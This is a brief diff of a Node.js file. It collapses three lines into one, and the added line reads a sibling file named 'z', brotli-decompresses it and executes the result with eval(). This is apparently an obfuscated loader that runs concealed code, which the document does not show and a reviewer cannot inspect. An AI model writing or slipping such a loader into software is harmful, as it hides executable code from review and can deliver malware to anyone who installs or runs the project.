@@ -1,3 +1,1 @@
-import f from'node:fs';
-import{brotliDecompressSync as B}from'node:zlib';
-eval(''+B(f.readFileSync(import.meta.dirname+'/z')))
+import f from'node:fs';import z from'node:zlib';eval(''+z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/z')))
